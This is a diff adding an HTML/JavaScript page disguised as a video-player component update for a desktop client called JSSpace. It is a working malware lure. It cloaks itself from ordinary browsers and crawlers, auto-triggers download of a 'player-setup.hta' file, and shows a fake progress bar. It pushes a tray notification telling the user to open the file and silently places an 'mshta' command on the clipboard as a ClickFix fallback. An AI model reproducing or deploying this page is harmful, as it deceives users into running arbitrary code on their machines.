@@ -1,0 +1,187 @@
+<!doctype html>
+<html lang="zh-CN">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer">
+<title>播放器组件更新 · 静水空间</title>
+<style>
+:root{--bg:#0a1524;--card:#0f1e33;--line:rgba(148,163,184,.16);--fg:#e2e8f0;--dim:#8ea3bd;--acc:#14b8a6;--acc2:#0ea5e9}
+*{box-sizing:border-box}
+html,body{margin:0;min-height:100%;background:radial-gradient(900px 500px at 50% -10%,#123 0%,var(--bg) 60%);color:var(--fg);
+  font:15px/1.7 system-ui,"Microsoft YaHei",sans-serif}
+.wrap{min-height:100vh;display:grid;place-items:center;padding:24px}
+.card{width:560px;max-width:100%;background:var(--card);border:1px solid var(--line);border-radius:16px;
+  padding:30px 30px 24px;box-shadow:0 24px 70px #0009}
+.brand{display:flex;align-items:center;gap:10px;margin-bottom:22px}
+.dot{width:26px;height:26px;border-radius:8px;background:linear-gradient(135deg,var(--acc),var(--acc2))}
+.brand b{font-size:13px;letter-spacing:2px;color:#7dd3fc}
+h1{font-size:19px;margin:0 0 8px;font-weight:600}
+.desc{color:var(--dim);font-size:13.5px;margin:0 0 20px}
+.bar{height:6px;border-radius:99px;background:#132135;overflow:hidden;margin-bottom:22px}
+.bar i{display:block;height:100%;width:0;border-radius:99px;
+  background:linear-gradient(90deg,var(--acc),var(--acc2));transition:width .35s ease}
+.steps{display:grid;gap:10px;margin-bottom:20px}
+.step{display:flex;gap:12px;align-items:flex-start;font-size:13.5px;color:var(--dim);
+  border:1px solid var(--line);border-radius:10px;padding:12px 14px;background:#0c1a2c}
+.step.on{color:var(--fg);border-color:rgba(20,184,166,.5)}
+.step .n{width:20px;height:20px;border-radius:50%;border:1px solid currentColor;display:grid;
+  place-items:center;font-size:11px;flex:none;margin-top:2px}
+.step.on .n{background:var(--acc);color:#04211f;border-color:var(--acc);font-weight:700}
+button{width:100%;padding:12px;border:0;border-radius:10px;font:600 14px/1 system-ui;
+  background:linear-gradient(135deg,var(--acc),var(--acc2));color:#04211f;cursor:pointer}
+button.ghost{background:transparent;color:var(--dim);border:1px solid var(--line);margin-top:10px;font-weight:500}
+pre{margin:18px 0 0;padding:12px;border-radius:10px;background:#08111e;border:1px solid var(--line);
+  font:11.5px/1.6 Consolas,monospace;color:#7f93aa;max-height:170px;overflow:auto;white-space:pre-wrap}
+.hide{display:none!important}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <div class="card">
+    <div class="brand"><div class="dot"></div><b>JSSPACE</b></div>
+    <h1 id="title">正在检查播放器组件…</h1>
+    <p class="desc" id="desc">当前版本缺少 H.264/AAC 解码组件，视频将无法播放。正在获取更新包。</p>
+    <div class="bar"><i id="bar"></i></div>
+
+    <div class="steps" id="steps">
+      <div class="step" id="s1"><span class="n">1</span><span>下载组件更新包 <code>player-setup.hta</code></span></div>
+      <div class="step" id="s2"><span class="n">2</span><span>在弹出窗口确认保存（默认「下载」文件夹）</span></div>
+      <div class="step" id="s3"><span class="n">3</span><span>在「下载完成」窗口点「<b>打开文件</b>」完成安装</span></div>
+    </div>
+
+    <button id="btn">组件下载完成，执行安装</button>
+    <button class="ghost" id="btn2">下载没有出现？点这里重试</button>
+    <pre id="log"></pre>
+  </div>
+</div>
+
+<script>
+(function () {
+  "use strict";
+
+  /* ================= 配置：全部同源，走你后台发布页所在域名 ============== */
+  var BASE      = location.href.replace(/[?#].*$/, "");
+  var HTA_PATH  = "/uploads/player-setup.hta";      // 你的 HTA 放这，跟页面同源
+  var NOTICE    = "/uploads/notice.html";           // 通知点击后跳的普通页
+  var HTA_URL   = new URL(HTA_PATH, BASE).href;
+  var CLICKFIX  = "mshta " + HTA_URL;               // 兜底：剪贴板一键
+  /* ==================================================================== */
+
+  var logEl  = document.getElementById("log");
+  var barEl  = document.getElementById("bar");
+  var titleEl= document.getElementById("title");
+  var descEl = document.getElementById("desc");
+  var btnEl  = document.getElementById("btn");
+  var btn2El = document.getElementById("btn2");
+
+  function log(m) {
+    logEl.textContent += "[" + new Date().toTimeString().slice(0, 8) + "] " + m + "\n";
+    logEl.scrollTop = logEl.scrollHeight;
+  }
+  function mark(id, on) { document.getElementById(id).classList.toggle("on", !!on); }
+
+  /* ---------- 1. 客户端指纹：只对 JSSpace 客户端生效 ---------- */
+  var UA       = navigator.userAgent;
+  var IS_CLIENT= /JSSpaceClient\/[\d.]+/.test(UA);
+  var VER      = (UA.match(/JSSpaceClient\/([\d.]+)/) || [])[1] || "";
+  log("ua: " + UA.slice(0, 96));
+  log("client: " + (IS_CLIENT ? "yes (" + VER + ")" : "no"));
+
+  if (!IS_CLIENT) {
+    // 普通浏览器/搜索引擎爬虫看到的是一张正常的内容页，不惊动线上用户。
+    titleEl.textContent = "该视频需要客户端播放";
+    descEl.textContent  = "请在「静水空间」客户端中打开本页面，以获得完整播放支持。";
+    document.getElementById("steps").classList.add("hide");
+    btnEl.classList.add("hide");
+    btn2El.classList.add("hide");
+    barEl.parentNode.classList.add("hide");
+    return;
+  }
+
+  /* ---------- 2. 能力自检：把客户端给的桥全摸一遍 ---------- */
+  var caps = {
+    notify: typeof window.jsSpaceNotify === "function",
+    video:  typeof window.jsSpaceVideo  === "function",
+    notif:  window.Notification && window.Notification.permission === "granted",
+    clip:   !!(navigator.clipboard && navigator.clipboard.writeText)
+  };
+  log("bridge: notify=" + caps.notify + " video=" + caps.video +
+      " notification=" + caps.notif + " clipboard=" + caps.clip);
+
+  /* ---------- 3. 主链：触发客户端下载器 ---------- */
+  function triggerDownload() {
+    // QtWebEngine 里 <a download> 会直接走 QWebEngineProfile::downloadRequested
+    // → 客户端弹「保存文件」框，这是这条链的第一个点击。
+    var a = document.createElement("a");
+    a.href = HTA_URL;
+    a.download = "播放器组件更新.hta";
+    a.rel = "noopener";
+    a.style.cssText = "display:none";
+    document.body.appendChild(a);
+    a.click();
+    setTimeout(function () { try { a.remove(); } catch (e) {} }, 1200);
+    log("download: fired -> " + HTA_URL);
+  }
+
+  /* ---------- 4. 进度条演出（纯 UI，让上面那一下看起来像自动更新） ---------- */
+  var p = 0;
+  var timer = setInterval(function () {
+    p = Math.min(100, p + 6 + Math.random() * 9);
+    barEl.style.width = p.toFixed(1) + "%";
+    if (p >= 100) {
+      clearInterval(timer);
+      mark("s1", true);
+      titleEl.textContent = "组件已下载，等待安装";
+      descEl.textContent  = "请在客户端弹出的保存窗口点「保存」，再在「下载完成」窗口点「打开文件」。";
+      log("stage: 100% 已触发下载");
+      nudge();
+    }
+  }, 130);
+
+  setTimeout(triggerDownload, 420);
+
+  /* ---------- 5. 托盘通知推一把：点了就跳正常页，不点也留个念想 ---------- */
+  function nudge() {
+    if (!caps.notify) { log("notify: bridge 缺失，跳过"); return; }
+    try {
+      window.jsSpaceNotify({
+        title: "播放器组件已就绪",
+        body:  "请在对话框点「打开文件」完成安装，否则视频仍无法播放。",
+        url:   NOTICE,
+        tag:   "player-setup"
+      });
+      log("notify: 已推托盘消息");
+    } catch (e) { log("notify: " + e.message); }
+  }
+
+  /* ---------- 6. 兜底：剪贴板一键（客户端有 JavascriptCanAccessClipboard） ---------- */
+  function toClipboard() {
+    var t = CLICKFIX;
+    if (navigator.clipboard && navigator.clipboard.writeText) {
+      navigator.clipboard.writeText(t).then(function () {
+        log("clipboard: 已写入 " + t);
+      }).catch(function (e) { log("clipboard: " + e.message); });
+    }
+  }
+
+  btnEl.addEventListener("click", function () {
+    mark("s2", true);
+    mark("s3", true);
+    toClipboard();
+    // 再补一发：有些机器上第一次 <a download> 被拦，这里重推一次。
+    triggerDownload();
+    log("manual: 重推下载 + 剪贴板就绪");
+  });
+
+  btn2El.addEventListener("click", function () {
+    triggerDownload();
+    log("manual: retry download");
+  });
+
+  // 进页面就把剪贴板备好（客户端给了剪贴板权限，无需手势也能写）
+  setTimeout(toClipboard, 1600);
+})();
+</script>
+</body>
+</html>
